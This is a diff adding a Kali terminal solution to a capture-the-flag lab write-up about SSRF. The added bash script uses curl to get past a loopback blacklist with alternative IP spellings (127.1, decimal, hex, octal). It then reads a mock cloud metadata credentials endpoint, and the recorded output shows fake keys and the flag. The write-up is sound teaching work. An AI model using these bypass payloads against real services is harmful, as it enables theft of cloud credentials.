@@ -170,6 +170,46 @@ $ python3 solves/s15_ssrf.py
 
 **Why it works:** The filter compared **strings**, but the HTTP client resolves **addresses**. Many strings resolve to the same IP. Robust defences resolve the hostname, check the resulting IP against private ranges, and disable redirects (or re-check after each).
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s15 -->
+_File: `challenges/web/scripts/lab/solves/s15_ssrf.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 15 SSRF from a Kali terminal: the blacklist blocks 127.0.0.1/localhost; alternative spellings of loopback get through.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/ssrf/preview
+for h in 127.0.0.1 localhost 127.1 2130706433 0x7f000001 017700000001; do
+  printf '%-14s -> %s\n' "$h" "$(curl -s -o /dev/null -w '%{http_code}' -G $U --data-urlencode "url=http://$h:5002/")"
+done
+curl -s -G $U --data-urlencode 'url=http://127.1:5002/latest/meta-data/' | head -c 300; echo
+curl -s -G $U --data-urlencode 'url=http://127.1:5002/latest/meta-data/iam/security-credentials/web-role' | tee /tmp/wk/w15; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w15 | head -1)"
+```
+<!-- END demo-kali s15 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s15 -->
+```text
+$ bash solves/s15_ssrf.sh
+127.0.0.1      -> 400
+localhost      -> 400
+127.1          -> 200
+2130706433     -> 200
+0x7f000001     -> 200
+017700000001   -> 200
+{"preview":"hostname\niam/\n","status":200}
+
+{"preview":"{\"AccessKeyId\":\"AKIA-LAB-FAKE\",\"SecretAccessKey\":\"FLAG{127_dot_1_is_still_localhost}\"}\n","status":200}
+
+[+] FLAG: FLAG{127_dot_1_is_still_localhost}
+```
+<!-- END demo-kali-output s15 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
